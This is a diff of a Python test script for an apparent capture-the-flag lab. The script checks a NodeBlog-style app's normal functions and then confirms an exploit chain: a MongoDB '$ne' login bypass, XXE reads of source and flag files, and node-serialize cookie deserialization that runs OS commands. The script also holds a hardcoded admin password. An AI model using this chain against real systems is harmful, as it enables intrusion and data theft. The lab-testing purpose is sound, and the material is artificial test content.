@@ -88,7 +88,7 @@ def execute_cookie(command):
     assert status == 200 and "Blog Articles" in body
 
 
-print("[1/11] Public blog is available")
+print("[1/13] Public blog is available")
 _, home = send("/")
 assert "Blog Articles" in home and "UHC Qualifiers" in home
 assert "Staff Notes" not in home
@@ -98,26 +98,25 @@ try:
 except urllib.error.HTTPError as err:
     assert err.code == 404
 
-print("[2/14] Ordinary bad login behavior")
+print("[2/13] Ordinary bad login behavior")
 _, body = post_form("/login", {"user": "unknown", "password": "wrong"})
 assert "Invalid Username" in body
 _, body = post_form("/login", {"user": "admin", "password": "wrong"})
 assert "Invalid Password" in body
 
-print("[3/14] A valid username/password login opens the author interface")
-normal = urllib.request.build_opener(
-    urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar())
-)
+print("[3/13] A valid username/password login opens the author interface")
+normal_jar = http.cookiejar.CookieJar()
+normal = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(normal_jar))
 _, normal_home = post_form(
     "/login",
     {"user": "admin", "password": "IppsecSaysPleaseSubscribe"},
     opener=normal,
 )
 assert "New Article" in normal_home and "Upload" in normal_home
-assert any(cookie.name == "auth" for cookie in normal.handlers[0].cookiejar)
+assert any(cookie.name == "auth" for cookie in normal_jar)
 print("PASS: normal credentials create a working authenticated author session")
 
-print("[4/14] Author content management: create, edit and delete")
+print("[4/13] Author content management: create, edit and delete")
 guest = urllib.request.build_opener(
     urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar())
 )
@@ -154,7 +153,7 @@ assert "Business Acceptance Draft Updated" in author_home
 _, deleted_home, delete_url = post_form_location(
     f"/articles/{created_slug}/delete", {}, opener=normal
 )
-assert delete_url.rstrip("/").endswith(":5000") or delete_url.rstrip("/").endswith("/")
+assert delete_url.rstrip("/").endswith(":5000")
 assert "Business Acceptance Draft Updated" not in deleted_home
 expect_http_error(f"/articles/{created_slug}", 404, opener=normal)
 print("PASS: create persists, edit updates the same record, delete removes it; guest cannot manage articles")
@@ -165,16 +164,16 @@ _, normal_protected = send("/articles/new", opener=normal)
 assert "Login" in normal_protected and "New Article" not in normal_protected
 print("PASS: ordinary login session logout revokes author access")
 
-print("[5/14] URL-encoded bracket input remains scalar")
+print("[5/13] URL-encoded bracket input remains scalar")
 _, body = post_form("/login", {"user": "admin", "password[$ne]": "wrong" })
 assert "Invalid Password" in body or "Invalid Username" in body
 
-print("[6/14] Real MongoDB operator authentication bypass")
+print("[6/13] Real MongoDB operator authentication bypass")
 _, home = post_json("/login", {"user": "admin", "password": {"$ne": "wrong"}})
 assert "New Article" in home and "Upload" in home
 assert any(c.name == "auth" for c in jar)
 
-print("[5/11] Challenge 01 Flag is in protected article data")
+print("[7/13] Challenge 01 Flag is in protected article data")
 _, staff = send("/articles/staff-notes")
 assert EXPECTED_01 in staff
 print("PASS: Flag 01 reached after the intended NoSQL authentication bypass")
@@ -194,7 +193,7 @@ assert edited_home.count('href="/articles/my-first-node-app"') == 1
 assert "My First Node App — Updated" in edited_home
 print("PASS: edit updates the original MongoDB article without creating a duplicate")
 
-print("[7/14] Legitimate XML import fills the editor and can be saved")
+print("[8/13] Legitimate XML import fills the editor and can be saved")
 _, editor = upload_xml(
     "<post><title>Imported XML Draft</title><description>Alpha from XML</description>"
     "<markdown>Beta from XML</markdown></post>"
@@ -213,26 +212,26 @@ _, public_home = send("/")
 assert f'href="/articles/{imported_slug}"' in public_home
 print("PASS: a normal XML import can be reviewed in the editor and persisted as an article")
 
-print("[8/14] Real libxml2 XXE discloses application source")
+print("[9/13] Real libxml2 XXE discloses application source")
 source = xxe_file("/opt/blog/server.js")
 assert "require('node-serialize')" in source
 assert "serialize.unserialize" in source and "cookie_secret" in source
 
-print("[9/14] Challenge 02 Flag is retrieved through XXE")
+print("[10/13] Challenge 02 Flag is retrieved through XXE")
 xxe_result = xxe_file("/opt/blog/challenge-data/xxe-flag.txt")
 assert EXPECTED_02 in xxe_result
 print("PASS: Flag 02 reached through the real XML external entity parser")
 
-print("[10/14] Real node-serialize IIFE executes an OS command")
+print("[11/13] Real node-serialize IIFE executes an OS command")
 execute_cookie("id > /tmp/nodeblog-rce-proof")
 assert "uid=10001(nodeblog)" in xxe_file("/tmp/nodeblog-rce-proof")
 
-print("[11/14] Challenge 03 Flag is retrieved through the real RCE path")
+print("[12/13] Challenge 03 Flag is retrieved through the real RCE path")
 execute_cookie("cat /home/nodeblog/user.txt > /tmp/nodeblog-flag03-proof")
 assert EXPECTED_03 in xxe_file("/tmp/nodeblog-flag03-proof")
 print("PASS: Flag 03 reached through node-serialize command execution")
 
-print("[12/14] Final Flag is not a public static route")
+print("[13/13] Final Flag is not a public static route")
 try:
     send("/user.txt")
     raise AssertionError("Flag leaked over static HTTP")
